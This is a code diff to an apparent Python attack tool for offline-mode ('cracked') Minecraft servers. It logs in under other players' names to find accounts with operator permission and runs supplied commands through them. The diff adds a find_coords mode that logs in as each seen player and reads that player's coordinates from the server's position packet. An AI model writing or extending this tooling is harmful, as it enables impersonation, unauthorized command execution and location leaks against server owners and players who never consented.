@@ -6536,6 +6536,7 @@ def _op_finder_ids(protocol):
             "config_known_packs": 15,
             "config_code_of_conduct": 20,
             "play_entity_event": 35,
+            "play_position": 74,
             "play_login": 51,
             "play_keep_alive": 46,
             "play_disconnect": 33,
@@ -6547,6 +6548,7 @@ def _op_finder_ids(protocol):
             "config_known_packs": 15,
             "config_code_of_conduct": 20,
             "play_entity_event": 34,
+            "play_position": 73,
             "play_login": 50,
             "play_keep_alive": 45,
             "play_disconnect": 32,
@@ -6558,6 +6560,7 @@ def _op_finder_ids(protocol):
             "config_known_packs": 14,
             "config_code_of_conduct": 19,
             "play_entity_event": 34,
+            "play_position": 72,
             "play_login": 49,
             "play_keep_alive": 44,
             "play_disconnect": 32,
@@ -6667,14 +6670,16 @@ def _op_client_information_body():
 
 
 def _op_probe(host, port, username, protocol, proxy=None, commands=None,
-              claim_commands=None, cancel_event=None):
+              claim_commands=None, cancel_event=None, want_coords=False):
     """Log in as one offline username and check the gamemode-switcher permission.
 
-    Returns a dict with ``outcome`` in ``op``/``no_op``/``throttled``/
-    ``disconnect``/``online``/``error``/``cancelled`` and a human-readable
-    ``message``.  If ``commands`` are supplied they run only on the first
-    op account (coordinated by ``claim_commands``).  When ``cancel_event`` is
-    set after an op is found, other in-flight probes exit early.
+    Returns a dict with ``outcome`` in ``op``/``no_op``/``coords``/
+    ``throttled``/``disconnect``/``online``/``error``/``cancelled`` and a
+    human-readable ``message``.  With ``want_coords`` the probe returns as
+    soon as the server sends the initial player position packet.  If
+    ``commands`` are supplied they run only on the first op account
+    (coordinated by ``claim_commands``).  When ``cancel_event`` is set after
+    an op is found, other in-flight probes exit early.
     """
     ids = _op_finder_ids(protocol)
     if ids is None:
@@ -6716,11 +6721,17 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
             now = time.monotonic()
             if now > deadline:
                 if state == "play" and player_id is not None:
+                    if want_coords:
+                        return {"outcome": "error",
+                                "message": "No position packet received"}
                     return {"outcome": "no_op",
                             "message": "No gamemode-switcher permission"}
                 return {"outcome": "error",
                         "message": "Timed out while checking permissions"}
             if play_deadline is not None and now > play_deadline:
+                if want_coords:
+                    return {"outcome": "error",
+                            "message": "No position packet received"}
                 return {"outcome": "no_op",
                         "message": "No gamemode-switcher permission"}
             packets += 1
@@ -6732,6 +6743,9 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
                     sock, compression_threshold)
             except socket.timeout:
                 if state == "play" and player_id is not None:
+                    if want_coords:
+                        return {"outcome": "error",
+                                "message": "No position packet received"}
                     return {"outcome": "no_op",
                             "message": "No gamemode-switcher permission"}
                 return {"outcome": "error",
@@ -6862,9 +6876,26 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
                     # Do not wait forever for a permission event; an
                     # unprivileged client simply never receives one.
                     if play_deadline is None:
-                        play_deadline = (
-                            time.monotonic() + OP_FINDER_PLAY_GRACE)
+                        grace = (max(OP_FINDER_PLAY_GRACE, 5.0)
+                                 if want_coords else OP_FINDER_PLAY_GRACE)
+                        play_deadline = time.monotonic() + grace
                     continue
+                if want_coords and packet_id == ids["play_position"]:
+                    try:
+                        p = pos
+                        _, p = read_varint_from_bytes(buf, p)
+                        if p + 24 > len(buf):
+                            continue
+                        x, y, z = struct.unpack_from(">ddd", buf, p)
+                        return {
+                            "outcome": "coords",
+                            "message": f"{x:.2f}, {y:.2f}, {z:.2f}",
+                            "x": x,
+                            "y": y,
+                            "z": z,
+                        }
+                    except Exception:
+                        continue
                 if packet_id == ids["play_entity_event"]:
                     try:
                         entity_id = struct.unpack(
@@ -6874,6 +6905,8 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
                     except Exception:
                         continue
                     if player_id is None or entity_id != player_id:
+                        continue
+                    if want_coords:
                         continue
                     if 24 <= event_id <= 28:
                         level = event_id - 24
@@ -6932,7 +6965,8 @@ def _op_probe(host, port, username, protocol, proxy=None, commands=None,
 
 
 def find_ops(host, port, names, on_status=None, on_result=None,
-             stop_event=None, stop_on_op=True, commands=None):
+             stop_event=None, stop_on_op=True, commands=None,
+             want_coords=False):
     """Try every seen name on a cracked server and report op permission.
 
     The first connection runs alone.  The second joins after a short pause so
@@ -7057,7 +7091,8 @@ def find_ops(host, port, names, on_status=None, on_result=None,
                 host, port, name, protocol,
                 commands=norm_commands,
                 claim_commands=claim_commands,
-                cancel_event=cancel_event)
+                cancel_event=cancel_event,
+                want_coords=want_coords)
 
         # First join must succeed; a disconnect here means the server is
         # refusing us (whitelist, ban, throttle, online-mode, etc.).
@@ -7069,7 +7104,8 @@ def find_ops(host, port, names, on_status=None, on_result=None,
             outcome == "disconnect" and _op_is_whitelist_reason(first_reason))
         results[first] = outcome
         result(first, outcome, first_reason)
-        if outcome not in ("op", "no_op") and not first_whitelisted:
+        success_outcomes = ("coords",) if want_coords else ("op", "no_op")
+        if outcome not in success_outcomes and not first_whitelisted:
             reason = first_reason or "Disconnected"
             if outcome == "online":
                 note_online_mode()
@@ -7239,6 +7275,15 @@ def find_ops(host, port, names, on_status=None, on_result=None,
         return finish(False, "Stopped")
     except Exception as exc:
         return finish(False, display_text(str(exc) or "Op Finder failed", 300))
+
+
+def find_coords(host, port, names, on_status=None, on_result=None,
+                stop_event=None):
+    """Log in as each seen name and report its initial player coordinates."""
+    return find_ops(
+        host, port, names, on_status=on_status, on_result=on_result,
+        stop_event=stop_event, stop_on_op=False, commands=None,
+        want_coords=True)
 
 
 def whitelist_velocity_message(message):
